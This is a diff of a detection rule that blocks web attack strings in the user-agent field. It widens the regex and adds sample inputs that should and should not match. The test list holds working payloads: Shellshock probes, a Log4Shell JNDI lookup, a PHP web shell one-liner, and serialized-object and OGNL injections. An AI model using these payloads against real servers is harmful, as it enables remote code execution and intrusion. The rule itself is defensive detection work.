@@ -4,14 +4,20 @@ family = "attack-command"
 action = "block"
 technique = "T1190"
 field = "agent"
-pattern = '''\(\)\s*\{\s*(?::\s*)?;\s*\}\s*;|\$\{(jndi|\$\{|env:|lower:)|<\?php\s|<script[\s>]'''
+pattern = '''\b[OC]:\d{1,4}:\\?"[\w\\]|\b(?:eval|assert|system|passthru|shell_exec|base64_decode|file_put_contents|call_user_func(?:_array)?)\s*\(\s*(?:\\?['"]|[$@]|\w{3,40}\()|%\{\s*\(?[#@]|\bunion\s+(?:all\s+)?select\b|\(\)\s*\{[^}]{0,80};\s*\}\s*;|\$\{(jndi|\$\{|env:|lower:)|<\?php\s|<script[\s>]'''
 detects = [
+  '''() { foo;};echo;''',
+  '''a|O:7:"Example":1:{}''',
+  '''assert("1")''',
+  '''%{#a}''',
   '''() {                              :; }; id''',
   '''() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;''',
   '''${jndi:ldap://203.0.113.5/a}''',
   '''<?php system($_GET["c"]); ?>''',
 ]
 ignores = [
+  '''Evaluator/1.0 (system check)''',
+  '''MyApp/2.0 (O:12)''',
   '''Mozilla/5.0 (iPhone; CPU iPhone OS 18_2 like Mac OS X) AppleWebKit/605.1.15''',
   '''Mozilla/5.0 (compatible; PHP-Client/2.0)''',
 ]
